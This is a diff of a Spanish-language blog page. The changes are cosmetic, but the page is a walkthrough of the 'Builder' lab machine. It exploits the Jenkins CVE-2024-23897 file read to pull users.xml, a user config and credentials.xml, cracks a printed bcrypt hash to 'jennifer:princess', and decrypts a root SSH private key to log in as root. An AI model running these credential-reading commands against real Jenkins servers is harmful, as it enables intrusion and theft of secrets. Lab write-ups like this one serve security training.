@@ -65,7 +65,7 @@
   
   
     
-    <link rel="stylesheet" href="/scss/custom.min.b542c2069173a6437c963df33773ba9d7c9ad7e72d8efb53c86d0b8b4e219b56.css" integrity="sha256-tULCBpFzpkN8lj3zN3O6nXya1&#43;ctjvtTyG0Li04hm1Y=" crossorigin="anonymous" media="screen" />
+    <link rel="stylesheet" href="/scss/custom.min.610ec726cc2e9adabeec9b8f7367bd9f73d81ad586b027174f1e71af6c3a5322.css" integrity="sha256-YQ7HJswumtq&#43;7JuPc2e9n3PYGtWGsCcXTx5xr2w6UyI=" crossorigin="anonymous" media="screen" />
   
 
 
@@ -228,7 +228,7 @@
 </h1>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap -p- --open -sS -vvv --min-rate <span style="color:#a5d6ff">5000</span> -n -Pn 10.10.11.74 -oG allPorts
-</span></span></code></pre></div><img alt="Captura de Builder Machine: Enumeración Nmap" width="1177" height="380" decoding="async" src="/images/Pasted image 20250926155642.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Builder Machine: Enumeración Nmap" width="1177" height="380" decoding="async" src="/images/Pasted image 20250926155642.png">
 <p>Vemos información importante, como la versión de Jetty 10.0.18, y que se utiliza Jenkins</p>
 <h1 id="enumeración-puerto-http-8080">
   Enumeración puerto HTTP 8080
@@ -238,12 +238,12 @@
   </a>
 </h1>
 <p>Utilizando la herramienta whatweb sobre el puerto 8080 nos encontramos con la versión de Jenkins 2.441</p>
-<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1899" height="165" loading="lazy" decoding="async" src="/images/Pasted image 20250926160057.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1899" height="165" loading="lazy" decoding="async" src="/images/Pasted image 20250926160057.png">
 <p>Viendo la página web nos muestra el dashboard de Jenkins</p>
-<p><img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1911" height="987" loading="lazy" decoding="async" src="/images/Pasted image 20250926164333.png" style="width:100%; height:auto; display:block; margin:auto;">También nos muestra que hay un apartado de &ldquo;Credentials&rdquo;, donde nos muestra está creado un SSH RSA para el usuario root</p>
-<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1835" height="528" loading="lazy" decoding="async" src="/images/Pasted image 20250926164709.png" style="width:100%; height:auto; display:block; margin:auto;">
+<p><img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1911" height="987" loading="lazy" decoding="async" src="/images/Pasted image 20250926164333.png">También nos muestra que hay un apartado de &ldquo;Credentials&rdquo;, donde nos muestra está creado un SSH RSA para el usuario root</p>
+<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="1835" height="528" loading="lazy" decoding="async" src="/images/Pasted image 20250926164709.png">
 <p>Además nos muestra un usuario válido &ldquo;jennifer&rdquo;</p>
-<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="918" height="321" loading="lazy" decoding="async" src="/images/Pasted image 20250926164747.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Enumeración puerto HTTP 8080" width="918" height="321" loading="lazy" decoding="async" src="/images/Pasted image 20250926164747.png">
 <h1 id="explotación-lfi-cve-2024-23897">
   Explotación LFI CVE-2024-23897
   <a class="heading-link" href="#explotaci%c3%b3n-lfi-cve-2024-23897">
@@ -252,7 +252,7 @@
   </a>
 </h1>
 <p>Si buscamos por la versión de Jenkins encontramos un LFI</p>
-<p><img alt="Captura de Builder Machine: Explotación LFI CVE-2024-23897" width="909" height="392" loading="lazy" decoding="async" src="/images/Pasted image 20250926165017.png" style="width:100%; height:auto; display:block; margin:auto;">Hay un script que permite realizar la vulnerabilidad, pero también hay una forma manual de utilizarla:</p>
+<p><img alt="Captura de Builder Machine: Explotación LFI CVE-2024-23897" width="909" height="392" loading="lazy" decoding="async" src="/images/Pasted image 20250926165017.png">Hay un script que permite realizar la vulnerabilidad, pero también hay una forma manual de utilizarla:</p>
 <p><a href="https://github.com/vulhub/vulhub/blob/master/jenkins/CVE-2024-23897/README.md"  class="external-link" target="_blank" rel="noopener">https://github.com/vulhub/vulhub/blob/master/jenkins/CVE-2024-23897/README.md</a></p>
 <p>Para hacerlo primero debemos command-line client &ldquo;jeknkins-cli.jar&rdquo;</p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>curl http://10.10.11.10:8080/jnlpJars/jenkins-cli.jar -o jenkins-cli.jar
@@ -271,20 +271,20 @@
 el archivo <code>/var/jenkins_home/users/users.xml</code> contiene nombres de usuarios de jenkins con el nombre de su directorio, en este caso <code>jennifer_12108429903186576833</code>
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>java -jar jenkins-cli.jar -s http://10.10.11.10:8080/ -http connect-node <span style="color:#a5d6ff">&#34;@/var/jenkins_home/users/users.xml&#34;</span>
-</span></span></code></pre></div><img alt="Captura de Builder Machine: Archivos de usuario" width="1586" height="363" loading="lazy" decoding="async" src="/images/Pasted image 20250926173246.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Builder Machine: Archivos de usuario" width="1586" height="363" loading="lazy" decoding="async" src="/images/Pasted image 20250926173246.png">
 <p>Sabiendo el nombre del directorio podemos ver su archivo de configuración en</p>
 <p><code>/var/jenkins_home/users/&lt;nombre_usuario&gt;_.../config.xml</code></p>
 <p><strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>java -jar jenkins-cli.jar -s http://10.10.11.10:8080/ -http connect-node <span style="color:#a5d6ff">&#34;@/var/jenkins_home/users/jennifer_12108429903186576833/config.xml&#34;</span>
 </span></span></code></pre></div><p>Donde encontramos el hash de la contraseña de jennifer</p>
-<img alt="Captura de Builder Machine: Archivos de usuario" width="1891" height="381" loading="lazy" decoding="async" src="/images/Pasted image 20250926173553.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Archivos de usuario" width="1891" height="381" loading="lazy" decoding="async" src="/images/Pasted image 20250926173553.png">
 <p>Que es <code>jbcrypt:$2a$10$UwR7BpEH.ccfpi1tv6w/XuBtS44S7oUpR2JYiobqxcDQJeN/L4l1a</code>
 Lo guardaremos en hash.txt, y utilizamos john para desencriptarla
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john --format<span style="color:#ff7b72;font-weight:bold">=</span>bcrypt --wordlist<span style="color:#ff7b72;font-weight:bold">=</span>/usr/share/wordlists/rockyou.txt hash.txt
-</span></span></code></pre></div><img alt="Captura de Builder Machine: Archivos de usuario" width="1319" height="281" loading="lazy" decoding="async" src="/images/Pasted image 20250926173752.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Builder Machine: Archivos de usuario" width="1319" height="281" loading="lazy" decoding="async" src="/images/Pasted image 20250926173752.png">
 <p>Con las credenciales: <code>jennifer:princess</code> nos conectaremos al login de Jenkins</p>
-<img alt="Captura de Builder Machine: Archivos de usuario" width="557" height="469" loading="lazy" decoding="async" src="/images/Pasted image 20250926173917.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Archivos de usuario" width="557" height="469" loading="lazy" decoding="async" src="/images/Pasted image 20250926173917.png">
 <h1 id="obtención-consola-root">
   Obtención consola root
   <a class="heading-link" href="#obtenci%c3%b3n-consola-root">
@@ -303,9 +303,9 @@ Lo guardaremos en hash.txt, y utilizamos john para desencriptarla
 <p>Haremos el siguiente comando para obtener la PrivateKey encripatada
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>java -jar jenkins-cli.jar -s http://10.10.11.10:8080/ -http connect-node <span style="color:#a5d6ff">&#34;@/var/jenkins_home/credentials.xml&#34;</span>
-</span></span></code></pre></div><img alt="Captura de Builder Machine: Método 1" width="1907" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20250926174737.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Builder Machine: Método 1" width="1907" height="767" loading="lazy" decoding="async" src="/images/Pasted image 20250926174737.png">
 <p>Al final aparece el usuario dueño dela private key, en este caso root</p>
-<img alt="Captura de Builder Machine: Método 1" width="1514" height="220" loading="lazy" decoding="async" src="/images/Pasted image 20250926182636.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 1" width="1514" height="220" loading="lazy" decoding="async" src="/images/Pasted image 20250926182636.png">
 <p>Copiamos solo lo que está dentro de <code>&lt;privateKey&gt;</code> y lo guardamos en un archivo llamado rsa.txt</p>
 <p>y para eliminar los espacios de la rsa.txt haremos el siguiente comando
 <strong>Comando:</strong></p>
@@ -313,13 +313,13 @@ Lo guardaremos en hash.txt, y utilizamos john para desencriptarla
 </span></span></code></pre></div><p>Ahora vamos a <code>http://10.10.11.10:8080/script</code> en la consola debemos pegar la siguiente línea: <code>println(hudson.util.Secret.fromString(&quot;{XXX=}&quot;).getPlainText())</code> donde las XXX son el texto copiado en rsa.key</p>
 <pre tabindex="0"><code>println(hudson.util.Secret.fromString(&#34;{XXX=}&#34;).getPlainText())
 </code></pre><p>Al correrlo obtendremos la RSA de root</p>
-<img alt="Captura de Builder Machine: Método 1" width="1554" height="794" loading="lazy" decoding="async" src="/images/Pasted image 20250926182319.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 1" width="1554" height="794" loading="lazy" decoding="async" src="/images/Pasted image 20250926182319.png">
 <p>copiamos la RSA y creamos id_rsa en nuestra máquina local, y le damos permiso 600</p>
-<img alt="Captura de Builder Machine: Método 1" width="750" height="929" loading="lazy" decoding="async" src="/images/Pasted image 20250926182410.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 1" width="750" height="929" loading="lazy" decoding="async" src="/images/Pasted image 20250926182410.png">
 <p>y luegos nos conectamos con el siguiente comando
 <strong>Comando:</strong></p>
 <div class="highlight"><pre tabindex="0" style="color:#e6edf3;background-color:#0d1117;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh root@10.10.11.10 -i id_rsa
-</span></span></code></pre></div><img alt="Captura de Builder Machine: Método 1" width="693" height="691" loading="lazy" decoding="async" src="/images/Pasted image 20250926182448.png" style="width:100%; height:auto; display:block; margin:auto;">
+</span></span></code></pre></div><img alt="Captura de Builder Machine: Método 1" width="693" height="691" loading="lazy" decoding="async" src="/images/Pasted image 20250926182448.png">
 <h2 id="método-2">
   Método 2:
   <a class="heading-link" href="#m%c3%a9todo-2">
@@ -330,17 +330,17 @@ Lo guardaremos en hash.txt, y utilizamos john para desencriptarla
 <p>Como encontramos http://10.10.11.10:8080/credentials anteriormente en [[#Enumeración puerto HTTP 8080]], vamos a ese recurso ahora que estámos logueados
 damos click a los iconos y llegamos a http://10.10.11.10:8080/manage/credentials/store/system/domain/_/
 Le damos a la llave que aparece a la derecha</p>
-<img alt="Captura de Builder Machine: Método 2" width="1822" height="358" loading="lazy" decoding="async" src="/images/Pasted image 20250926183552.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 2" width="1822" height="358" loading="lazy" decoding="async" src="/images/Pasted image 20250926183552.png">
 <p>y en inspeccionar vemos &ldquo;Concealed for Confidentiality&rdquo;</p>
-<img alt="Captura de Builder Machine: Método 2" width="1897" height="710" loading="lazy" decoding="async" src="/images/Pasted image 20250926183631.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 2" width="1897" height="710" loading="lazy" decoding="async" src="/images/Pasted image 20250926183631.png">
 <p>Copiamos el value que aparece ahí</p>
-<img alt="Captura de Builder Machine: Método 2" width="971" height="120" loading="lazy" decoding="async" src="/images/Pasted image 20250926183653.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 2" width="971" height="120" loading="lazy" decoding="async" src="/images/Pasted image 20250926183653.png">
 <p>creamos un rsa.txt en nuestra máquina local</p>
-<img alt="Captura de Builder Machine: Método 2" width="1905" height="433" loading="lazy" decoding="async" src="/images/Pasted image 20250926183818.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 2" width="1905" height="433" loading="lazy" decoding="async" src="/images/Pasted image 20250926183818.png">
 <p>vamos a http://10.10.11.10/script y pegamos el siguiente código</p>
 <pre tabindex="0"><code>println(hudson.util.Secret.decrypt(&#34;{XXX=}&#34;))
 </code></pre><p>y obtenemos el id_rsa</p>
-<img alt="Captura de Builder Machine: Método 2" width="1617" height="846" loading="lazy" decoding="async" src="/images/Pasted image 20250926183959.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 2" width="1617" height="846" loading="lazy" decoding="async" src="/images/Pasted image 20250926183959.png">
 <h2 id="método-3">
   Método 3:
   <a class="heading-link" href="#m%c3%a9todo-3">
@@ -349,10 +349,10 @@ Le damos a la llave que aparece a la derecha</p>
   </a>
 </h2>
 <p>Primeto vemos la siguiente ruta http://10.10.11.10:8080/manage/pluginManager/installed en busca de los plugins de SSH instalados</p>
-<img alt="Captura de Builder Machine: Método 3" width="1616" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20250926184438.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 3" width="1616" height="667" loading="lazy" decoding="async" src="/images/Pasted image 20250926184438.png">
 <p>Ahora en el dashboard le damos a &ldquo;Create a job&rdquo;</p>
-<p><img alt="Captura de Builder Machine: Método 3" width="759" height="527" loading="lazy" decoding="async" src="/images/Pasted image 20250926184517.png" style="width:100%; height:auto; display:block; margin:auto;">Creamos una Pipeline con cualquier nombre</p>
-<p><img alt="Captura de Builder Machine: Método 3" width="1061" height="789" loading="lazy" decoding="async" src="/images/Pasted image 20250926184544.png" style="width:100%; height:auto; display:block; margin:auto;">Bajamos hacia Pipeline script y pegamos el siguiente código, recordando cambiar la ip y usuario según corresponda</p>
+<p><img alt="Captura de Builder Machine: Método 3" width="759" height="527" loading="lazy" decoding="async" src="/images/Pasted image 20250926184517.png">Creamos una Pipeline con cualquier nombre</p>
+<p><img alt="Captura de Builder Machine: Método 3" width="1061" height="789" loading="lazy" decoding="async" src="/images/Pasted image 20250926184544.png">Bajamos hacia Pipeline script y pegamos el siguiente código, recordando cambiar la ip y usuario según corresponda</p>
 <pre tabindex="0"><code>pipeline {
     agent any
     stages {
@@ -368,13 +368,13 @@ Le damos a la llave que aparece a la derecha</p>
     }
 }
 </code></pre><p>Le damos a sabe y luego a build Now</p>
-<img alt="Captura de Builder Machine: Método 3" width="709" height="333" loading="lazy" decoding="async" src="/images/Pasted image 20250926184837.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 3" width="709" height="333" loading="lazy" decoding="async" src="/images/Pasted image 20250926184837.png">
 <p>En build history le damos click</p>
-<img alt="Captura de Builder Machine: Método 3" width="393" height="215" loading="lazy" decoding="async" src="/images/Pasted image 20250926184900.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 3" width="393" height="215" loading="lazy" decoding="async" src="/images/Pasted image 20250926184900.png">
 <p>y luego le damos a Console Output</p>
-<img alt="Captura de Builder Machine: Método 3" width="834" height="270" loading="lazy" decoding="async" src="/images/Pasted image 20250926184918.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 3" width="834" height="270" loading="lazy" decoding="async" src="/images/Pasted image 20250926184918.png">
 <p>y nos da el id_rsa de output</p>
-<img alt="Captura de Builder Machine: Método 3" width="1102" height="842" loading="lazy" decoding="async" src="/images/Pasted image 20250926184937.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Método 3" width="1102" height="842" loading="lazy" decoding="async" src="/images/Pasted image 20250926184937.png">
 <h1 id="pwneo-de-la-máquina">
   Pwneo de la máquina
   <a class="heading-link" href="#pwneo-de-la-m%c3%a1quina">
@@ -384,9 +384,9 @@ Le damos a la llave que aparece a la derecha</p>
 </h1>
 <p>Nos conectamos como lo hicimos anteriormente  con el id_rsa
 y obtenemos la flag de usuario</p>
-<img alt="Captura de Builder Machine: Pwneo de la máquina" width="475" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20250926185141.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Pwneo de la máquina" width="475" height="61" loading="lazy" decoding="async" src="/images/Pasted image 20250926185141.png">
 <p>y la flag de root</p>
-<img alt="Captura de Builder Machine: Pwneo de la máquina" width="351" height="51" loading="lazy" decoding="async" src="/images/Pasted image 20250926185200.png" style="width:100%; height:auto; display:block; margin:auto;">
+<img alt="Captura de Builder Machine: Pwneo de la máquina" width="351" height="51" loading="lazy" decoding="async" src="/images/Pasted image 20250926185200.png">
 y pwneamos la máquina
 
       </div>
